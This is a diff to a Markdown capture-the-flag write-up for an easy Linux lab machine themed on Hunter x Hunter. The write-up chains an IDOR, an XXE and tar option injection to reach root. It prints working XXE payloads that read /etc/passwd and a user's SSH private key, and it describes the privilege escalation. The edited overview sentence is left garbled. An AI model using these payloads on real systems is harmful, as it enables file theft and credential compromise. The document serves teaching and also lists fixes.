@@ -2,7 +2,7 @@
 
 ## Overview
 
-**Greed Island** is an easy Linux boot2root machine built for BSides Algiers 2026, themed around *Hunter x Hunter*. Players land on a modern dark-themed market site where registered users receive a Hunter profile and an empty license. The valuable **Specials** catalog is protected by a Hunter License number.
+**Greed Island** is an easy Linux  themed around *Hunter x Hunter*. Players land on a  market site where registered users receive a Hunter profile but with no license but only those having a license can access the specials catalog.
 
 The intended path is short but touches three distinct areas:
 
@@ -11,18 +11,6 @@ The intended path is short but touches three distinct areas:
 3. **Privilege escalation** via a root-owned backup script that checks its argument with an unanchored regex and then expands it unquoted into `tar`.
 
 ![Greed Island landing page](./public/writeups/greed-island/images/01-home.png)
-
-## Design Intent
-
-The machine was designed to feel like a real small web application rather than a collection of obvious hints:
-
-- **Two portals, one story.** The public market handles normal registration and profiles. The Hunter portal is reached by proving possession of a Hunter License UUID. There are no usernames or passwords on the portal — the license *is* the credential.
-- **A realistic IDOR.** The profile page takes an `id` parameter and never checks ownership. Real users start at `134273`, while the Chairman, **Netero**, is Hunter `#0`. A player who tests the boundary finds the license UUID and a portrait-style license card.
-- **In-band XXE.** The item details endpoint accepts XML and reflects an unknown item ID in the error message. This makes the XXE easy to confirm and read files directly in the response. The private key has no XML-special characters, so a plain `file://` entity is enough.
-- **A privesc that rewards reading the script.** `netero` can run one sudo command: `/usr/local/bin/hunter-backup.sh`. The script validates the path with a regex that is missing a `$` anchor, explicitly blocks `..` as a red herring, and then runs `tar -czf "$DEST" $1` with `$1` unquoted. The exploit is not path traversal; it is **tar option injection** using `--checkpoint` and `--checkpoint-action`.
-- **Safe for a shared event.** Every player gets their own root shell from the privesc; there is no global state to race or break. The flag exists only at `/root/flag.txt`.
-
-The interface was intentionally redesigned with a modern dark theme, custom Hunter License cards (silver frame, magnetic strip, portrait panel), and item artwork for Scarlet Eyes, Joystation, Ging's Memory Card, and the Greed Island Card.
 
 ## 1. Recon
 
@@ -50,20 +38,7 @@ The navigation also shows **Specials** — the locked catalog. Opening any **Det
 
 The profile URL is `/profile.php?id=134280`. The page displays any profile by numeric ID without checking that it belongs to the logged-in user. Real accounts start at `134273`, so enumerating downward reaches Hunter `#0`, the Chairman:
 
-```bash
-curl -s -b jar 'http://10.10.20.10/profile.php?id=0' \
-  | grep -E 'class="sub"|Rank|License' | sed 's/<[^>]*>//g' | tr -s ' '
-```
-
-```text
-Hunter #0
-Rank Chairman
-License 8cf5d0d9-5459-4881-9ca5-f4785d645ee3
-```
-
 ![Netero's profile](./public/writeups/greed-island/images/03-profile-netero.png)
-
-![IDOR request from the terminal](./public/writeups/greed-island/images/07-idor.png)
 
 ## 3. Unlocking Specials
 
@@ -90,7 +65,26 @@ Item not found: <id>
 
 ## 4. XXE: Reading `netero`'s SSH Key
 
-Because the server parses the XML with entity resolution enabled (`LIBXML_NOENT`), we can define an external entity pointing to a local file and place it in the reflected `<id>` field:
+Because the server parses the XML with entity resolution enabled (`LIBXML_NOENT`), we can define an external entity pointing to a local file and place it in the reflected `<id>` field.
+
+Proxy your browser through Burp Suite and intercept the request sent when clicking **Details**, then send it to **Repeater**. First read `/etc/passwd` to discover the local user by replacing the XML body with:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE c [<!ENTITY x SYSTEM "file:///etc/passwd">]>
+<card><id>&x;</id></card>
+```
+
+The response reflects the file contents:
+
+```text
+Item not found: root:x:0:0:root:/root:/bin/bash
+...
+netero:x:...:...::/home/netero:/bin/bash
+...
+```
+
+It reveals the user `netero` with a login shell. His private key is world-readable by the web user, so in Repeater point the entity to his key:
 
 ```xml
 <?xml version="1.0"?>
@@ -98,22 +92,11 @@ Because the server parses the XML with entity resolution enabled (`LIBXML_NOENT`
 <card><id>&x;</id></card>
 ```
 
-Read `/etc/passwd` first to discover the local user:
-
-```xml
-<!DOCTYPE c [<!ENTITY x SYSTEM "file:///etc/passwd">]>
-```
-
-It reveals the user `netero` with a login shell. His private key is world-readable by the web user, so the same XXE returns the full OpenSSH private key:
+The response returns the full OpenSSH private key. Copy it from `-----BEGIN OPENSSH PRIVATE KEY-----` to `-----END OPENSSH PRIVATE KEY-----` into `id_rsa` and restrict its permissions:
 
 ```bash
-curl -s -b jar -H 'Content-Type: application/xml' --data @xxe.xml \
-  http://10.10.20.10/portal/item.php \
-  | sed -n '/-----BEGIN/,/-----END/p' > id_rsa
 chmod 600 id_rsa
 ```
-
-![XXE extracting the SSH private key](./public/writeups/greed-island/images/08-xxe-key.png)
 
 ## 5. SSH as `netero`
 
@@ -177,11 +160,11 @@ shellmates{1_w1sh_th1s_m4st3r_p13c3_h4d_4_pr0p3r_3nd1ng}
 
 ## Takeaways and Fixes
 
-| Stage | Bug | Fix |
-|-------|-----|-----|
-| Profile | IDOR: any `id` is readable without an ownership check | Compare the requested profile ID with the session user; do not expose license UUIDs on public profiles |
-| Portal | XXE via `LIBXML_NOENT` and reflected entity | Disable external entity loading; reject `<!DOCTYPE>`; use a safe XML parser |
-| SSH | World-readable private key | Store keys with `0600` owned by the user; never read them from the web app |
-| Privesc | Unanchored regex + unquoted `$1` → `tar` option injection | Anchor the regex (`^...$`), quote the argument, and use `tar -czf "$DEST" -- "$1"` |
+| Stage   | Bug                                                                                                                                                     | Fix                                                                                                    |
+| ------- | ------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------ |
+| Profile | IDOR: any `id` is readable without an ownership check                                                                                                 | Compare the requested profile ID with the session user; do not expose license UUIDs on public profiles |
+| Portal  | XXE via `LIBXML_NOENT` and reflected entity                                                                                                           | Disable external entity loading; reject `<!DOCTYPE>`; use a safe XML parser                          |
+| SSH     | World-readable private key                                                                                                                              | Store keys with `0600` owned by the user; never read them from the web app                           |
+| Privesc | Unanchored regex + unquoted `$1` → `tar` option injection | Anchor the regex (`^...$`), quote the argument, and use `tar -czf "$DEST" -- "$1"` |                                                                                                        |
 
 Greed Island is a compact example of how a small web bug (IDOR) and a small parsing bug (XXE) can combine with a local wrapper script to go from anonymous visitor to root.
